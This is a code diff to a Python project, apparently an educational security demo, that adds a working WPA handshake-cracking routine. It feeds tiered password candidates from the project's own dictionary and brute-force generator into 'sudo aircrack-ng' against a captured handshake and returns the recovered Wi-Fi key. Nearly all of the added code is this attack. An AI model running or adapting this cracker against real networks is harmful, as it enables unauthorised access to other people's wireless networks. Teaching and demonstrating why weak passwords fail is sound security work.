@@ -163,3 +163,117 @@ def crack_handshake(cap_path: str, bssid: str, wordlist: str,
         say(f"KEY FOUND: {found}")
         return RealWifiResult(True, found, elapsed, "\n".join(tail))
     return RealWifiResult(False, seconds=elapsed, detail="\n".join(tail[-6:]) or "stopped/not in wordlist")
+
+
+# ---------------------------------------------------------------------------
+# Real handshake cracking driven by the project's OWN candidate generator
+# (attacks/dictionary_bruteforce.py) instead of a saved wordlist file:
+# same MSA/course-first priority, same name-pair combos, same mutation
+# rules -- streamed to aircrack-ng in waves, never materialized up-front.
+# ---------------------------------------------------------------------------
+from securevoice.attacks.dictionary_bruteforce import expand_candidates, iter_massive_candidates
+
+TIER_PRIORITY = "priority (first 20k -- MSA, course terms, name pairs)"
+TIER_FAST = "fast (full rule set, ~millions)"
+TIER_EXTENDED = "extended (billions, streamed -- slow)"
+WIFI_TIERS = (TIER_PRIORITY, TIER_FAST, TIER_EXTENDED)
+
+
+def _priority_candidates(limit: int = 20_000):
+    """The first `limit` candidates of the SAME priority-ordered stream the
+    extended search uses: MSA/course terms and name-pair compounds come
+    first, so a demo password built from those is found in seconds."""
+    import itertools
+    yield from itertools.islice(iter_massive_candidates(), limit)
+
+
+def _aircrack_on_file(cap_path: str, bssid: str, list_path: str,
+                      stop_event=None) -> str | None:
+    """One aircrack-ng run over a candidate file. Uses -l <keyfile> (not
+    stdout parsing): aircrack only writes that file when it actually finds
+    the key, which is unambiguous."""
+    keyfile = list_path + ".key"
+    if os.path.exists(keyfile):
+        os.remove(keyfile)
+    proc = subprocess.Popen(
+        ["sudo", "aircrack-ng", "-w", list_path, "-b", bssid, "-l", keyfile, cap_path],
+        stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, text=True, bufsize=1)
+    for _line in proc.stdout:
+        if stop_event is not None and stop_event.is_set():
+            proc.terminate()
+            break
+    proc.wait(timeout=30)
+    if os.path.exists(keyfile):
+        key = open(keyfile, encoding="utf-8", errors="replace").read().strip()
+        if key:
+            return key
+    return None
+
+
+def crack_handshake_with_generator(cap_path: str, bssid: str,
+                                   tier: str = TIER_PRIORITY,
+                                   on_event=None, stop_event=None,
+                                   wave_size: int = 500_000) -> RealWifiResult:
+    """Cracks the captured handshake using dictionary_bruteforce.py's own
+    candidate logic -- no wordlist file to prepare or remember.
+
+    TIER_PRIORITY  : first 20k priority-ordered candidates -> seconds.
+    TIER_FAST      : full expand_candidates() rule set, written once to a
+                     temp file (a few million lines) -> minutes on a CPU.
+    TIER_EXTENDED  : iter_massive_candidates() streamed in `wave_size`
+                     chunks through temp files -> hours; honest fallback.
+
+    NOTE ON SPEED: each candidate costs aircrack-ng one PBKDF2-HMAC-SHA1
+    (4096 iterations), so expect thousands/sec, NOT the millions/sec the
+    in-app simulation shows for plain string comparison. That difference is
+    itself a good discussion point.
+    """
+    _require("aircrack-ng")
+    say = (lambda m: on_event(m)) if on_event else (lambda m: None)
+    if not has_handshake(cap_path, bssid):
+        return RealWifiResult(False, detail="no complete WPA handshake in this capture")
+
+    start = time.perf_counter()
+    tried = 0
+    with tempfile.TemporaryDirectory() as tmp:
+        def _run(cands_iter, label):
+            nonlocal tried
+            path = os.path.join(tmp, "cands.txt")
+            with open(path, "w", encoding="utf-8", errors="replace") as f:
+                n = 0
+                for c in cands_iter:
+                    f.write(c + "\n"); n += 1
+            tried += n
+            say(f"{label}: {n:,} candidates -> aircrack-ng ...")
+            return _aircrack_on_file(cap_path, bssid, path, stop_event)
+
+        if tier == TIER_PRIORITY or tier not in WIFI_TIERS:
+            found = _run(_priority_candidates(), "priority tier")
+            if found:
+                return RealWifiResult(True, found, time.perf_counter() - start,
+                                      f"found after ~{tried:,} candidates")
+            say("priority tier missed -- switch to 'fast' tier to continue")
+
+        elif tier == TIER_FAST:
+            found = _run(iter(expand_candidates()), "fast tier (full rules)")
+            if found:
+                return RealWifiResult(True, found, time.perf_counter() - start,
+                                      f"found after ~{tried:,} candidates")
+
+        else:  # TIER_EXTENDED
+            import itertools
+            gen = iter_massive_candidates()
+            while True:
+                if stop_event is not None and stop_event.is_set():
+                    break
+                wave = list(itertools.islice(gen, wave_size))
+                if not wave:
+                    break
+                found = _run(iter(wave), "extended tier")
+                if found:
+                    return RealWifiResult(True, found, time.perf_counter() - start,
+                                          f"found after ~{tried:,} candidates")
+                say(f"extended tier: {tried:,} candidates tried so far, continuing ...")
+
+    return RealWifiResult(False, seconds=time.perf_counter() - start,
+                          detail=f"not found in the chosen tier (~{tried:,} candidates)")
